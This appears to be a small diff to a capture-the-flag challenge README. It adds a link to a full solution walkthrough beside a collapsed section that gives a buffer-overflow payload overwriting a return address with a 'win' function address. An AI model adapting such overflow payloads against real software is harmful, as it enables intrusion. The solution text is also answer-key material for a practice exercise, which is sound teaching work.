@@ -71,6 +71,8 @@ print(io.recvall(timeout=2))
 
 ## Solution
 
+**Full walkthrough: [SOLUTION.md](SOLUTION.md)**
+
 <details><summary>Show</summary>
 
 Exploit payload: `struct.pack("<I", 72) + b"A"*64 + struct.pack("<Q", win_addr)`.
